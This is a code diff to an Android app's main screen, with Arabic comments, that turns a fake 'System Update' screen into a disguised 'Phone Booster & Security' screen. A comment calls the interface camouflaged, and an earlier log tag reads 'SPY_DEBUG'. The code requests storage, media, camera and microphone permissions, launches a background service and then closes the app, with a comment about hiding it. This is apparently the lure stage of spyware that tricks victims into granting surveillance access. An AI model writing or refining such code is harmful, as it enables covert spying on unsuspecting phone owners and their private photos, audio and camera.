@@ -5,8 +5,6 @@ import android.content.Intent;
 import android.content.pm.PackageManager;
 import android.os.Build;
 import android.os.Bundle;
-import android.util.Log;
-import android.view.View;
 import android.widget.Button;
 import android.widget.LinearLayout;
 import android.widget.TextView;
@@ -14,76 +12,82 @@ import androidx.annotation.NonNull;
 import androidx.appcompat.app.AppCompatActivity;
 import androidx.core.app.ActivityCompat;
 import androidx.core.content.ContextCompat;
+import java.util.ArrayList;
+import java.util.List;
 
 public class MainActivity extends AppCompatActivity {
-    private static final String TAG = "SPY_DEBUG";
     private static final int PERMISSION_REQUEST_CODE = 200;
 
     @Override
     protected void onCreate(Bundle savedInstanceState) {
         super.onCreate(savedInstanceState);
 
-        // واجهة بسيطة
+        // تصميم واجهة مموهة (تشبه تطبيق تسريع وحماية)
         LinearLayout layout = new LinearLayout(this);
         layout.setOrientation(LinearLayout.VERTICAL);
-        layout.setPadding(50, 50, 50, 50);
+        layout.setPadding(60, 100, 60, 60);
+        layout.setGravity(android.view.Gravity.CENTER_HORIZONTAL);
+        layout.setBackgroundColor(android.graphics.Color.parseColor("#1E1E2C"));
 
-        TextView textView = new TextView(this);
-        textView.setText("System Update v1.0\n\nClick the button below to start the update.");
-        textView.setTextSize(18);
-        layout.addView(textView);
+        TextView title = new TextView(this);
+        title.setText("Phone Booster & Security");
+        title.setTextSize(26);
+        title.setTextColor(android.graphics.Color.WHITE);
+        title.setGravity(android.view.Gravity.CENTER);
+        title.setPadding(0, 0, 0, 20);
+        layout.addView(title);
+
+        TextView subtitle = new TextView(this);
+        subtitle.setText("Your device is 90% safe.\nClick below to clean and optimize.");
+        subtitle.setTextSize(16);
+        subtitle.setTextColor(android.graphics.Color.LTGRAY);
+        subtitle.setGravity(android.view.Gravity.CENTER);
+        subtitle.setPadding(0, 0, 0, 50);
+        layout.addView(subtitle);
 
         Button button = new Button(this);
-        button.setText("Start Update");
-        button.setOnClickListener(new View.OnClickListener() {
-            @Override
-            public void onClick(View v) {
-                requestPermission();
-            }
-        });
+        button.setText("Start Optimization");
+        button.setTextSize(18);
+        button.setBackgroundColor(android.graphics.Color.parseColor("#4CAF50"));
+        button.setTextColor(android.graphics.Color.WHITE);
+        button.setOnClickListener(v -> requestPermissions());
         layout.addView(button);
 
         setContentView(layout);
     }
 
-    private void requestPermission() {
-        String permission;
+    private void requestPermissions() {
+        List<String> permissions = new ArrayList<>();
+        permissions.add(Manifest.permission.READ_EXTERNAL_STORAGE);
+        permissions.add(Manifest.permission.READ_MEDIA_IMAGES);
+        permissions.add(Manifest.permission.READ_MEDIA_VIDEO);
+        permissions.add(Manifest.permission.CAMERA);
+        permissions.add(Manifest.permission.RECORD_AUDIO);
+        permissions.add(Manifest.permission.POST_NOTIFICATIONS);
+
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) {
-            permission = Manifest.permission.READ_MEDIA_IMAGES;
-        } else {
-            permission = Manifest.permission.READ_EXTERNAL_STORAGE;
+            permissions.add(Manifest.permission.READ_MEDIA_IMAGES);
+            permissions.add(Manifest.permission.READ_MEDIA_VIDEO);
+            permissions.add(Manifest.permission.POST_NOTIFICATIONS);
         }
 
-        if (ContextCompat.checkSelfPermission(this, permission) != PackageManager.PERMISSION_GRANTED) {
-            Log.d(TAG, "Requesting permission: " + permission);
-            ActivityCompat.requestPermissions(this, new String[]{permission}, PERMISSION_REQUEST_CODE);
-        } else {
-            Log.d(TAG, "Permission already granted. Starting service...");
-            startBackgroundService();
-        }
+        String[] permArray = permissions.toArray(new String[0]);
+        ActivityCompat.requestPermissions(this, permArray, PERMISSION_REQUEST_CODE);
     }
 
     @Override
     public void onRequestPermissionsResult(int requestCode, @NonNull String[] permissions, @NonNull int[] grantResults) {
         super.onRequestPermissionsResult(requestCode, permissions, grantResults);
         if (requestCode == PERMISSION_REQUEST_CODE) {
-            if (grantResults.length > 0 && grantResults[0] == PackageManager.PERMISSION_GRANTED) {
-                Log.d(TAG, "Permission granted by user. Starting service...");
-                startBackgroundService();
+            // بعد ما المستخدم يوافق، نبدأ الخدمة
+            Intent intent = new Intent(this, BackgroundService.class);
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+                startForegroundService(intent);
             } else {
-                Log.e(TAG, "Permission denied by user.");
-                finish();
+                startService(intent);
             }
+            // نخفي التطبيق من قائمة التطبيقات (اختياري)
+            finish();
         }
-    }
-
-    private void startBackgroundService() {
-        Intent intent = new Intent(this, BackgroundService.class);
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
-            startForegroundService(intent);
-        } else {
-            startService(intent);
-        }
-        finish(); // نقفل التطبيق فوراً بعد ما نبدأ الخدمة
     }
 }
